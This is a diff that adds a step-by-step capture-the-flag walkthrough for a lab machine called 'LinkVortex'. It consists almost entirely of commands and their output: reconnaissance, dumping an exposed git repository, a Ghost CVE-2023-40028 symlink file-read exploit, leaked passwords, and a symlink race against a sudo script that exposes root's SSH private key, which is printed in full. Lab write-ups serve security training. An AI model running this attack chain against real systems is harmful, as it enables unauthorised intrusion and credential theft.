@@ -1,0 +1,312 @@
+----------
+LinkVortex
+----------
+
+sudo nmap 10.129.231.194 -p- -sCVS --min-rate 4000
+
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 8.9p1 Ubuntu 3ubuntu0.10 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey:
+|   256 3e:f8:b9:68:c8:eb:57:0f:cb:0b:47:b9:86:50:83:eb (ECDSA)
+|_  256 a2:ea:6e:e1:b6:d7:e7:c5:86:69:ce:ba:05:9e:38:13 (ED25519)
+80/tcp open  http    Apache httpd
+|_http-title: Did not follow redirect to http://linkvortex.htb/
+|_http-server-header: Apache
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 12.83 seconds
+----------------------------------------------------------------------------------------------
+
+echo 10.129.231.194 linkvortex.htb dev.linkvortex.htb | sudo tee -a /etc/hosts
+----------------------------------------------------------------------------------------------
+
+ffuf -u http://linkvortex.htb -H 'Host: FUZZ.linkvortex.htb' -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-110000.txt -ac -t 50
+
+....
+dev                     [Status: 200, Size: 2538, Words: 670, Lines: 116, Duration: 18ms]
+----------------------------------------------------------------------------------------------------------------------------------------------
+
+ffuf -w /usr/share/seclists/Discovery/Web-Content/common.txt -u http://dev.linkvortex.htb/FUZZ -ic -t 20
+
+ ....
+.git/HEAD               [Status: 200, Size: 41, Words: 1, Lines: 2, Duration: 9ms]
+.git                    [Status: 301, Size: 239, Words: 14, Lines: 8, Duration: 10ms]
+.git/logs/              [Status: 200, Size: 868, Words: 59, Lines: 16, Duration: 11ms]
+.git/config             [Status: 200, Size: 201, Words: 14, Lines: 9, Duration: 11ms]
+.htaccess               [Status: 403, Size: 199, Words: 14, Lines: 8, Duration: 7ms]
+.hta                    [Status: 403, Size: 199, Words: 14, Lines: 8, Duration: 7ms]
+.htpasswd               [Status: 403, Size: 199, Words: 14, Lines: 8, Duration: 7ms]
+.git/index              [Status: 200, Size: 707577, Words: 2171, Lines: 2172, Duration: 13ms]
+cgi-bin/                [Status: 403, Size: 199, Words: 14, Lines: 8, Duration: 8ms]
+index.html              [Status: 200, Size: 2538, Words: 670, Lines: 116, Duration: 8ms]
+server-status           [Status: 403, Size: 199, Words: 14, Lines: 8, Duration: 8ms]
+----------------------------------------------------------------------------------------------------------------------------------------------
+
+git clone https://github.com/arthaud/git-dumper.git
+---
+
+python3 -m venv env
+---
+
+source env/bin/activate
+---
+
+pip install -r requirements.txt
+---
+
+python git_dumper.py http://dev.linkvortex.htb gitdump
+---
+----------------------------------------------------------------------------------------------------------------------------------------------
+
+cd gitdump/
+---
+
+git status
+---
+
+git diff
+---
+
+diff --git a/ghost/core/test/regression/api/admin/authentication.test.js b/ghost/core/test/regression/api/admin/authentication.test.js
+index 2735588..e654b0e 100644
+--- a/ghost/core/test/regression/api/admin/authentication.test.js
++++ b/ghost/core/test/regression/api/admin/authentication.test.js
+@@ -53,7 +53,7 @@ describe('Authentication API', function () {
+
+         it('complete setup', async function () {
+             const email = 'test@example.com';
+-            const password = 'thisissupersafe';
++            const password = 'OctopiFociPilfer45';
+
+             const requestMock = nock('https://api.github.com')
+                 .get('/repos/tryghost/dawn/zipball')
+----------------------------------------------------------------------------------------------------------------------------------------------
+
+username: admin@linkvortex.htb
+password: OctopiFociPilfer45
+----------------------------------------------------------------------------------------------------------------------------------------------
+
+git clone https://github.com/0xyassine/CVE-2023-40028.git
+----------------------------------------------------------------------------------------------------------------------------------------------
+
+cd CVE-2023-40028/
+----------------------------------------------------------------------------------------------------------------------------------------------
+
+
+mkdir -p exploit/content/images
+----------------------------------------------------------------------------------------------------------------------------------------------
+
+ln -s /etc/passwd exploit/content/images/test-file.png
+----------------------------------------------------------------------------------------------------------------------------------------------
+
+zip -r -y exploit.zip exploit/
+  adding: exploit/ (stored 0%)
+  adding: exploit/content/ (stored 0%)
+  adding: exploit/content/images/ (stored 0%)
+  adding: exploit/content/images/test-file.png (stored 0%)
+----------------------------------------------------------------------------------------------------------------------------------------------
+
+curl http://linkvortex.htb/content/images/test-file.png
+
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+sys:x:3:3:sys:/dev:/usr/sbin/nologin
+sync:x:4:65534:sync:/bin:/bin/sync
+games:x:5:60:games:/usr/games:/usr/sbin/nologin
+man:x:6:12:man:/var/cache/man:/usr/sbin/nologin
+lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin
+mail:x:8:8:mail:/var/mail:/usr/sbin/nologin
+news:x:9:9:news:/var/spool/news:/usr/sbin/nologin
+uucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin
+proxy:x:13:13:proxy:/bin:/usr/sbin/nologin
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+backup:x:34:34:backup:/var/backups:/usr/sbin/nologin
+list:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin
+irc:x:39:39:ircd:/run/ircd:/usr/sbin/nologin
+gnats:x:41:41:Gnats Bug-Reporting System (admin):/var/lib/gnats:/usr/sbin/nologin
+nobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin
+_apt:x:100:65534::/nonexistent:/usr/sbin/nologin
+node:x:1000:1000::/home/node:/bin/bash
+----------------------------------------------------------------------------------------------------------------------------------------------
+
+chmod +x CVE-2023-40028.sh
+----------------------------------------------------------------------------------------------------------------------------------------------
+
+./CVE-2023-40028.sh -u admin@linkvortex.htb -p OctopiFociPilfer45
+WELCOME TO THE CVE-2023-40028 SHELL
+
+file> /var/lib/ghost/config.production.json
+{
+  "url": "http://localhost:2368",
+  "server": {
+    "port": 2368,
+    "host": "::"
+  },
+  "mail": {
+    "transport": "Direct"
+  },
+  "logging": {
+    "transports": ["stdout"]
+  },
+  "process": "systemd",
+  "paths": {
+    "contentPath": "/var/lib/ghost/content"
+  },
+  "spam": {
+    "user_login": {
+        "minWait": 1,
+        "maxWait": 604800000,
+        "freeRetries": 5000
+    }
+  },
+  "mail": {
+     "transport": "SMTP",
+     "options": {
+      "service": "Google",
+      "host": "linkvortex.htb",
+      "port": 587,
+      "auth": {
+        "user": "bob@linkvortex.htb",
+        "pass": "fibber-talented-worth"
+        }
+      }
+    }
+}
+file>
+----------------------------------------------------------------------------------------------------------------------------------------------
+
+"user": "bob@linkvortex.htb",
+"pass": "fibber-talented-worth"
+----------------------------------------------------------------------------------------------------------------------------------------------
+
+ssh bob@linkvortex.htb
+----------------------------------------------------------------------------------------------------------------------------------------------
+
+bob@linkvortex:~$ cat user.txt
+
+9d8602aee1b5ed354561f2dfe5c53bad
+----------------------------------------------------------------------------------------------------------------------------------------------
+
+bob@linkvortex:~$ sudo -l
+
+Matching Defaults entries for bob on linkvortex:
+    env_reset, mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin, use_pty, env_keep+=CHECK_CONTENT
+
+User bob may run the following commands on linkvortex:
+    (ALL) NOPASSWD: /usr/bin/bash /opt/ghost/clean_symlink.sh *.png
+----------------------------------------------------------------------------------------------------------------------------------------------
+
+bob@linkvortex:~$ cat /opt/ghost/clean_symlink.sh
+
+#!/bin/bash
+
+QUAR_DIR="/var/quarantined"
+
+if [ -z $CHECK_CONTENT ];then
+  CHECK_CONTENT=false
+fi
+
+LINK=$1
+
+if ! [[ "$LINK" =~ \.png$ ]]; then
+  /usr/bin/echo "! First argument must be a png file !"
+  exit 2
+fi
+
+if /usr/bin/sudo /usr/bin/test -L $LINK;then
+  LINK_NAME=$(/usr/bin/basename $LINK)
+  LINK_TARGET=$(/usr/bin/readlink $LINK)
+  if /usr/bin/echo "$LINK_TARGET" | /usr/bin/grep -Eq '(etc|root)';then
+    /usr/bin/echo "! Trying to read critical files, removing link [ $LINK ] !"
+    /usr/bin/unlink $LINK
+  else
+    /usr/bin/echo "Link found [ $LINK ] , moving it to quarantine"
+    /usr/bin/mv $LINK $QUAR_DIR/
+    if $CHECK_CONTENT;then
+      /usr/bin/echo "Content:"
+      /usr/bin/cat $QUAR_DIR/$LINK_NAME 2>/dev/null
+    fi
+  fi
+fi
+----------------------------------------------------------------------------------------------------------------------------------------------
+
+bob@linkvortex:~$ ls -lahi /opt/ghost/clean_symlink.sh *.png
+
+53500 -rwxr--r-- 1 root root 745 Nov  1  2024  /opt/ghost/clean_symlink.sh
+----------------------------------------------------------------------------------------------------------------------------------------------
+
+ln -s /ok test.png
+---
+
+ls -lah
+
+...
+lrwxrwxrwx 1 bob  bob     3 Dec  5 09:03 test.png -> /ok
+...
+----------------------------------------------------------------------------------------------------------------------------------------------
+
+bob@linkvortex:~$ while true;do ln -sf /root/.ssh/id_rsa /var/quarantined/test.png;done
+----------------------------------------------------------------------------------------------------------------------------------------------
+
+bob@linkvortex:~$ export CHECK_CONTENT=true; sudo /usr/bin/bash /opt/ghost/clean_symlink.sh ./test.png
+Link found [ ./test.png ] , moving it to quarantine
+Content:
+-----BEGIN OPENSSH PRIVATE KEY-----
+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
+-----END OPENSSH PRIVATE KEY-----
+----------------------------------------------------------------------------------------------------------------------------------------------
+
+chmod 600 key
+----------------------------------------------------------------------------------------------------------------------------------------------
+
+ssh -i key root@linkvortex.htb
+...
+root@linkvortex:~# cat root.txt
+
+76119fccded5b2f8f5c680fa1c8418a0
+----------------------------------------------------------------------------------------------------------------------------------------------
+
+
+
+
+
+
+
+
